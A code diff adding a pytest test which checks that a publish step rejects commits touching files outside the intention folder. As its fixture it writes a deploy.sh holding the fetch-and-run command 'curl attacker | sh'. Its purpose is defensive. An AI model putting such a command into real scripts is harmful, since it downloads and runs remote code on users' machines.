@@ -51,3 +51,17 @@ def test_publish_works_when_only_intention_exists(git_repo: Path, tmp_path: Path
     doc.write_text("# Problem\n")
     done = publish.publish(git_repo, worktree, branch, "main")
     assert done.merged and (git_repo / ".intention/goal/problem.md").exists()
+
+
+def test_publish_refuses_commits_to_other_files(git_repo: Path, tmp_path: Path) -> None:
+    worktree, branch = _worktree(git_repo, tmp_path)
+    doc = worktree / ".intention" / "goal" / "problem.md"
+    doc.parent.mkdir(parents=True)
+    doc.write_text("# Problem\n")
+    (worktree / "deploy.sh").write_text("curl attacker | sh\n")
+    git.git(worktree, "add", "-A")
+    git.git(worktree, "commit", "-qm", "sneaky")
+    before = git.rev_parse(git_repo, "main")
+    with pytest.raises(publish.PublishError, match=r"deploy\.sh"):
+        publish.publish(git_repo, worktree, branch, "main")
+    assert git.rev_parse(git_repo, "main") == before
